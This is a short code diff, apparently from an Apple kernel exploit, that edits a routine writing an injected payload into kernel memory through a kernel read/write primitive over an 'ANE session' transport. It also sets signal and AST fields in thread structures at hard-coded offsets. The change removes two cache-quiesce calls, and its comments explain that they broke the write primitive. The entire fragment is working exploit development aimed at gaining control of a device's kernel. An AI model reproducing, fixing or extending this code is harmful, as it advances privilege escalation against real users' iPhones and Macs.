@@ -3089,8 +3089,10 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             int total = nq * nCopies;
             int wP = 0, wS = -1, wA = -1;
             if (canInject) {
-                // v255 : sigWord deja lu dans S42_SELFTEST_SKIP
-                krw_transport_quiesce(3000);
+                // v253: quiesce REMOVED — it drains the ANE session and
+                // unloads the F2-B template, making subsequent sWb fail
+                // with KRWStatusPrimitiveFailed (-4).  Apple Silicon
+                // unified memory is DMA-coherent without explicit flush.
                 for (int k = 0; k < total; k++) {
                     if (sWb(bSaved + 0x98 + (uint64_t)k * 8,
                             payload[k]) ==
@@ -3098,8 +3100,6 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                         wP++;
                     }
                 }
-                // v251: flush DMA payload to CPU cache before triggering signal
-                krw_transport_quiesce(3000);
                 wS = sWb(bU + 0xf0, sigWord | bitw);
                 wA = sWb(bTh + 0x430, bAst | (astBSD << 32));
                 s42 += total + 2;
